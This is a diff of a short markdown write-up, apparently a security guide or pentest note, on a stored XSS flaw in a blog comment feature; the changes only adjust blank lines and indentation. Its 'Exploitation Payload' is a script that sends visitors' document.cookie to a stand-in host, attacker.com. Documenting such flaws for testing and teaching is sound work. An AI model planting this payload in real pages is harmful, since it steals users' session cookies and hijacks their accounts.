@@ -3,7 +3,6 @@
 **Scenario**: Blog comment feature vulnerable to stored XSS
 
 **Detection**:
-
 ```
 POST /api/comments
 Content-Type: application/json
@@ -14,11 +13,10 @@ Content-Type: application/json
 **Observation**: Comment renders and script executes for all viewers
 
 **Exploitation Payload**:
-
 ```html
 <script>
-  var i = new Image();
-  i.src = 'https://attacker.com/steal?cookie=' + encodeURIComponent(document.cookie);
+var i = new Image();
+i.src = 'https://attacker.com/steal?cookie=' + encodeURIComponent(document.cookie);
 </script>
 ```
 
